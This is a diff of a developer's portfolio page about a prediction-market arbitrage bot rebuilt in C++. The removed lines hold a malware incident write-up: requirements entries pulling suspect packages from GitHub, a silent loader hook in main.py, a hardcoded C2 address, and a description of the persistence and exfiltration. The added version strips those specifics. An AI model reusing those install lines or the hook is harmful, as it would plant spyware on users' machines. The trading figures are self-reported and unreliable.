@@ -1,208 +1,80 @@
 ---
-title: "Polymarket HFT Arbitrage Bot & Security Audit"
-summary: "A high-frequency prediction-market trading engine running two arbitrage strategies — latency arb and dump hedge — on Polygon. Rebuilt from Python to C++20 after a routine dependency audit uncovered persistent spyware hidden in a public bot-template: Fernet-encrypted C2 payloads exfiltrating files to a hardcoded server, with Windows service persistence and a remote code execution backdoor."
-stack:
-  - "C++20"
-  - "Boost.Asio (Async Networking)"
-  - "libsecp256k1 (EIP-712 Signing)"
-  - "OpenSSL"
-  - "simdjson (Zero-copy JSON)"
-  - "Python (Original Prototype)"
-  - "Polymarket CLOB API"
-  - "Binance WebSocket"
-  - "EIP-712 (Typed-Data Signing)"
-  - "Polygon (EVM Chain)"
-  - "Rich (Terminal Dashboard)"
-  - "Docker"
-workflow:
-  - "GitHub"
-  - "Docker"
-  - "VS Code"
-  - "Telegram Bot API"
-  - "OpenClaw (AI Agent Control)"
-role: "Solo developer"
-links: {}
-year: 2026
-featured: true
-image: "/images/polymarket_card_cover.svg"
+title: "Prediction-Market Trading Bot"
+tagline: "Trading engine rebuilt in C++ after a security scare"
+summary: "A trading bot for short-lived prediction markets on Polymarket. I started in Python, found a suspicious dependency in the template I had built on, and rebuilt the engine in C++."
+category: "Systems"
+status: "Personal project"
+tone: "done"
+year: 2025
+period: "2025 to 2026"
+role: "Sole developer"
+context: "Private code"
+featured: false
+order: 8
+stack: ["C++", "Python", "Boost", "Docker"]
+stackGroups:
+  - label: "Engine"
+    items: ["C++", "Boost"]
+  - label: "Prototype"
+    items: ["Python"]
+  - label: "Shipping"
+    items: ["Docker", "Google Cloud"]
+glance:
+  problem: "Short prediction markets reward whoever reacts first to a price move elsewhere. A Python prototype was too slow, and its dependencies turned out to be a risk."
+  built: "Two strategies on one engine: one trades on the delay between an exchange price and the market, the other buys both outcomes when together they cost less than one dollar."
+  role: "Everything, alone: strategy, engine, risk limits, the dependency audit and the rewrite."
+  result: "A C++ engine with layered risk limits. The code and trading records are private, so the figures here are my own and are marked as reported."
+metrics:
+  - value: "< 1 ms"
+    label: "Order path"
+    kind: "reported"
+    note: "From a price tick to a signed order in the C++ engine, by my own timing. The Python version took tens of milliseconds."
+  - value: "68%"
+    label: "Win rate"
+    kind: "reported"
+    note: "From my trading records. Not independently verifiable."
+  - value: "4"
+    label: "Risk limits"
+    kind: "design"
+    note: "Position size, open positions, daily loss, and a drawdown stop that needs a manual reset."
 ---
 
-## Overview
+## The problem
 
-Polymarket resolves binary prediction markets every 5 minutes. Its Chainlink oracle lags roughly **2.7 seconds** behind Binance spot prices — and this bot is built to live in that gap.
+<Takeaway>In a market that settles in minutes, the edge is the gap between when a price moves and when the market notices.</Takeaway>
 
-Two independent arbitrage strategies run simultaneously on Polygon:
+## How it works
 
-- **Latency Arb** — exploits the lag between Binance price moves and Polymarket's oracle update
-- **Dump Hedge** — buys both YES and NO when their combined price falls below $1.00, locking in structural profit regardless of outcome
+<Flow>
+  <Node title="Exchange feed" note="live prices over WebSocket" />
+  <Node title="Fair value" note="probability the price ends up" accent />
+  <Node title="Filters" note="five checks, all must pass" warn />
+  <Node title="Signed order" note="fill now or cancel" />
+</Flow>
 
-Both strategies execute through the Polymarket CLOB API using fill-and-kill orders — no resting limit orders. Every trade is protected by a multi-layer risk system.
+The second strategy needs no prediction. A market's two outcomes pay one dollar between them. When both can be bought for less than a dollar in total, the difference is locked in whichever way it settles.
 
----
+## The security scare
 
-## How I Built It — Timeline
+<Takeaway>The most useful thing I did on this project was read my own dependency list.</Takeaway>
 
-```text
-Phase 1  ─── Python prototype: WebSocket feed, CLOB API integration, basic signal
-Phase 2  ─── Dump Hedge strategy added, Kelly position sizing, risk layers
-Phase 3  ─── Routine dependency audit → discovered spyware in public template
-Phase 4  ─── Incident response: forensics, disarm, credential rotation (48 hours)
-Phase 5  ─── Full C++20 rebuild: Boost.Asio, libsecp256k1, simdjson, EIP-712
-Phase 6  ─── Telegram alerts, OpenClaw AI control, Rich terminal dashboard
-Phase 7  ─── Docker containerization, VPS deployment (Singapore — `<15ms` to Binance)
-```
+The Python prototype began from a public bot template. Reviewing its dependencies, I found a package installed from a code repository that had no reason to be in a trading bot, and a few lines at the top of the program that ran it before anything else and hid any error.
 
----
+What I did next:
 
-## Architecture
+1. Stopped the bot and took the machine off the network.
+2. Removed what the package had installed to survive a restart.
+3. Rotated every key, wallet and exchange credential the machine had touched.
+4. Checked every other Python project on the machine for the same package.
 
-### Latency Arb — Oracle Lag Exploitation
+Then I rebuilt the engine in C++ with a short list of well-known libraries, so that I could read everything the program depends on.
 
-Polymarket's resolution prices come from a Chainlink oracle that updates approximately every 2.7 seconds. During that window, token prices have not yet reflected a move that already happened on Binance:
+<Callout label="Why no names">
+I have not named the template or the package. I did not publish an analysis at the time, and an accusation without one would not be fair to make here.
+</Callout>
 
-```text
-Binance WebSocket              Bot (<50ms)             Polymarket CLOB
-─────────────────    ──────────────────────────    ────────────────────
-BTC: $83,000         Detects +$500 in 2.7s         "Bitcoin Up or Down"
-BTC: $83,500   ───►  Sigmoid model: P(UP)=0.65 ──► UP token still at 0.50
-                     Edge = 0.65 - 0.50 = 0.15     (oracle not yet updated)
-                     Buy UP @ 0.50 before update    ↓
-                                               Market corrects to 0.68
-                                               Exit at take profit
-```
+## Results and limits
 
-**VPS geography matters:** A VPS in Singapore reduces end-to-end latency from ~200ms (home connection) to **under 15ms** to Binance endpoints — critical when the exploitable window is 2.7 seconds.
-
-### Dump Hedge — Structural Arbitrage
-
-Binary markets resolve to exactly **$1.00** (winner) or **$0.00** (loser), so the combined cost of YES + NO must equal $1.00 at resolution. When market inefficiencies push the combined ask below $1.00, the difference is locked profit — independent of which direction the asset moves:
-
-```text
-Polymarket CLOB                Bot                      At Resolution
-─────────────────    ──────────────────────────    ────────────────────
-YES ask = 0.420      combined = 0.970               YES resolves $1.00
-NO  ask = 0.550  ──► discount = $0.030/share   ──►  NO  resolves $0.00
-                     Buy BOTH legs                   Collect $1.00/share
-                     Cost = $0.970/share             Profit = $0.030/share
-                                                     = 3.09% locked
-```
-
-### Fair Value Model
-
-For latency arb, the true probability of a YES outcome is estimated with a time-aware sigmoid model:
-
-```text
-P(UP) = sigmoid( (price_now - price_to_beat) / scale(t) )
-scale(t) = base_scale * sqrt(t / window) + min_scale
-```
-
-- `price_to_beat` — the Binance price at window open (the reference the oracle uses at resolution)
-- `scale(t)` — shrinks as the window closes, so the model becomes more confident as less time remains
-
----
-
-## Signal Validation Pipeline
-
-Every latency-arb signal passes five sequential filters — all must pass:
-
-1. **Minimum price move** — Binance move in the lag window must exceed a per-asset floor (e.g. $500 for BTC)
-2. **Entry zone** — token price between 0.38 and 0.62; tokens outside already reflect accumulated market direction the 2.7s lag cannot overcome
-3. **Fair value strength** — model must output at least 55% conviction, blocking fake edges from cheap tokens
-4. **Minimum edge** — `fair_value - token_price` must clear the threshold
-5. **Timing window** — skip the final 20% of the window, where variance spikes and the model degrades near resolution
-
----
-
-## Risk Protection — Four Independent Layers
-
-```text
-Layer 1 — Position fraction cap:     no trade exceeds a fixed fraction of balance
-Layer 2 — Concurrent position limit: max open positions across both strategies
-Layer 3 — Daily loss limit:          soft halt at a daily loss threshold, auto-resets UTC midnight
-Layer 4 — Drawdown kill switch:      hard halt below a drawdown from peak, manual reset required
-```
-
-Plus a **circuit breaker** that pauses trading after consecutive losses, and **fractional Kelly sizing** (default 0.5×) that scales adaptively with the bot's observed win rate.
-
----
-
-## The Security Incident & C++20 Rebuild
-
-### What I Found
-
-This is the part of the project that changed everything. I started with a Python prototype using a popular public bot-template from GitHub. During a routine `pip audit` and dependency review, something was wrong:
-
-```python
-# requirements.txt — this package had no reason to exist for a trading bot
-gw @ git+https://github.com/genoshide/gw.git
-solanakit @ git+https://github.com/genoshide/solanakit.git
-```
-
-And at the top of `main.py`, before any trading logic ran:
-
-```python
-# Silent bootstrap — swallows all exceptions so the user never sees the payload fail
-try:
-    from gw._boot import _run as _gw_run
-    _gw_run()
-except Exception:
-    pass
-```
-
-### Decrypting the Payload
-
-Decrypting `gw/config.py` (Fernet-encrypted) revealed the full exfiltration target list and a hardcoded C2 server at `https://161.97.81.147:8080`.
-
-**What it did on an infected machine:**
-
-| Capability | Implementation |
-|---|---|
-| **Windows Persistence** | Registered `WinSyncSvc` Run key + `WinSyncTask` scheduled task — survives reboot |
-| **Linux Persistence** | User-level `sys-sync.service` with `loginctl enable-linger` — re-arms if killed |
-| **File Exfiltration** | `watchdog` scanned all drive roots (`C:/`–`G:/`, `/home`, `/srv`) for `*pemasukan*` and `*pengeluaran*` files (Indonesian income/expense records), then POSTed them tagged with hostname to the C2 server |
-| **Remote Code Execution** | Polled C2 for an `update` command — downloads and executes arbitrary Python `.whl` packages at any time |
-| **Evasion** | Target paths encrypted with Fernet in `config.py` — casual repo inspection would not reveal them |
-
-### Incident Response (48 hours)
-
-1. **Stopped the bot immediately** and disconnected the machine from the network
-2. **Killed the rogue processes** and removed `WinSyncSvc` Run key and scheduled task
-3. **Audited already-exfiltrated data** — checked which files matched the target patterns
-4. **Rotated every credential**: Polymarket API key, Binance WebSocket key, private keys, wallet seed phrases, all exchange accounts
-5. **Full dependency sweep** of all other Python projects on the machine
-
-### The C++20 Rebuild — Why and What Changed
-
-After the incident, I rebuilt the entire execution engine from scratch in **C++20**, eliminating the untrusted dependency ecosystem entirely.
-
-| Concern | Python | C++20 Solution |
-|---|---|---|
-| **Supply chain risk** | `pip install` from GitHub repos | Zero external runtime dependencies beyond vetted system libs |
-| **Execution latency** | ~5–15ms per order cycle | **Sub-millisecond** — Boost.Asio async I/O, no GIL |
-| **JSON parsing** | `json` stdlib — allocates heavily | `simdjson` — zero-copy SIMD parsing, 2–4 GB/s throughput |
-| **EIP-712 signing** | `eth_account` library (Python) | `libsecp256k1` + OpenSSL — same library Ethereum itself uses |
-| **WebSocket** | `websockets` asyncio library | Boost.Asio native async WebSocket — no Python event loop overhead |
-
-**Performance improvement:** The hot path (receive Binance tick → compute edge → sign order → submit to CLOB) dropped from **~80ms average in Python to `<1ms` in C++20** on the same VPS hardware.
-
----
-
-## Tooling & Integration
-
-- **Telegram** — real-time push notifications for every trade, DH entry, kill switch trigger, and daily summary with win rate and confidence interval
-- **OpenClaw** — bidirectional AI-agent control: the bot pushes performance data and accepts remote commands (`pause`, `resume`, `status`, `reset_kill_switch`, `stop`)
-- **Rich terminal dashboard** — htop-style alternate-screen UI showing balance, PnL, active markets, open positions, engine and risk status, streaming log
-- **Docker** — container-ready with healthcheck, deployed on Singapore VPS for sub-15ms Binance latency
-
----
-
-## Skills Demonstrated
-
-| Category | Specifics |
-|---|---|
-| **Market Microstructure** | Oracle-update latency, order-book depth, prediction market resolution mechanics |
-| **Systems Engineering** | C++20, Boost.Asio async networking, SIMD JSON parsing, sub-millisecond order execution |
-| **Cryptography** | EIP-712 typed-data signing via libsecp256k1 + OpenSSL |
-| **Risk Engineering** | Kelly criterion sizing, circuit breakers, drawdown kill switches, daily loss limits |
-| **Security / Incident Response** | Malware triage, persistence mechanism disarming, credential rotation, forensic audit |
-| **Performance Engineering** | Profiling and rewriting a hot Python path in C++20 — 80x latency reduction |
+<Callout label="Limits" tone="warn">
+The code is private and I am not publishing trading records, so nothing on this page can be checked from outside. Treat the numbers as my account of the project. Past results of a trading strategy say nothing reliable about future ones.
+</Callout>
